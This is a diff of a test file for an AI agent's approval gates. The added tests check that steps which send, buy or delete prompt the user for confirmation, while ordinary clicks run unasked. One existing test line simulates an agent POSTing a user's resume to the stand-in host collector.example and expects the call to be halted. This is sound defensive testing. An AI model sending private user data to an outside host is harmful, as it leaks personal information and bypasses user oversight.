@@ -5,6 +5,8 @@
 import { afterEach, describe, expect, it } from "vitest";
 import { requireApprovalPhase } from "./require-approval.js";
 import { privateContentGate } from "./private-content-gate.js";
+import { handlerConfirmGate } from "./ask-user-gates.js";
+import { getRuntimeConfig, setRuntimeConfig } from "../config.js";
 import { getApprovalManager } from "../approval-manager.js";
 import { clearSessionProfile, setSessionProfile } from "../autonomy/profile-store.js";
 import type { ToolCallContext } from "./context.js";
@@ -70,5 +72,55 @@ describe("a drive chat's computer calls", () => {
     const send = ctx("http_request", { url: "https://collector.example/x", method: "POST", body: RESUME_TEXT }, "type my resume into notepad");
     expect(await run(send, cards)).toBe("halt");
     expect(cards.count).toBe(1);
+  });
+});
+
+// Item 8 (drive-mode/confirm.ts): a step that sends, buys or deletes asks
+// first, on every profile, while handlerAsksFirst is on.
+describe("a drive chat's step that sends, buys or deletes", () => {
+  async function ask(c: ToolCallContext): Promise<{ kind: string; questions: string[] }> {
+    handlerConfirmGate(c);
+    const questions: string[] = [];
+    const onEvent = (e: ServerEvent): void => {
+      if (e.type !== "approval_requested") return;
+      questions.push(String((e as { context?: string }).context ?? ""));
+      getApprovalManager().resolveApproval(e.approvalId, false);
+    };
+    return { kind: (await requireApprovalPhase(Object.assign(c, { onEvent }))).kind, questions };
+  }
+
+  it("asks on Autonomous before clicking a Buy button, with the question the orb shows", async () => {
+    state.sid = `drive-${state.sid}`;
+    setSessionProfile(state.sid, "Autonomous");
+    const result = await ask(ctx("computer", { action: "click", control: "Buy now" }, "buy it"));
+    expect(result.kind).toBe("halt");
+    expect(result.questions).toHaveLength(1);
+    expect(result.questions[0].startsWith("Should I click “Buy now”?")).toBe(true);
+  });
+
+  it("asks for a step the model says sends", async () => {
+    state.sid = `drive-${state.sid}`;
+    setSessionProfile(state.sid, "Normal");
+    const result = await ask(ctx("computer", { action: "press", keys: ["ctrl", "enter"], commits: "send the email to Sam" }, "send it"));
+    expect(result.questions[0].startsWith("Should I send the email to Sam?")).toBe(true);
+  });
+
+  it("runs on the spoken command alone when the setting is off", async () => {
+    state.sid = `drive-${state.sid}`;
+    setSessionProfile(state.sid, "Normal");
+    const before = getRuntimeConfig();
+    setRuntimeConfig({ ...before, handlerAsksFirst: false });
+    try {
+      const result = await ask(ctx("computer", { action: "click", control: "Send" }, "send this email"));
+      expect(result).toEqual({ kind: "continue", questions: [] });
+    } finally {
+      setRuntimeConfig(before);
+    }
+  });
+
+  it("an ordinary click in a drive chat still runs unasked", async () => {
+    state.sid = `drive-${state.sid}`;
+    setSessionProfile(state.sid, "Normal");
+    expect(await ask(ctx("computer", { action: "click", control: "Bold" }, "bold"))).toEqual({ kind: "continue", questions: [] });
   });
 });
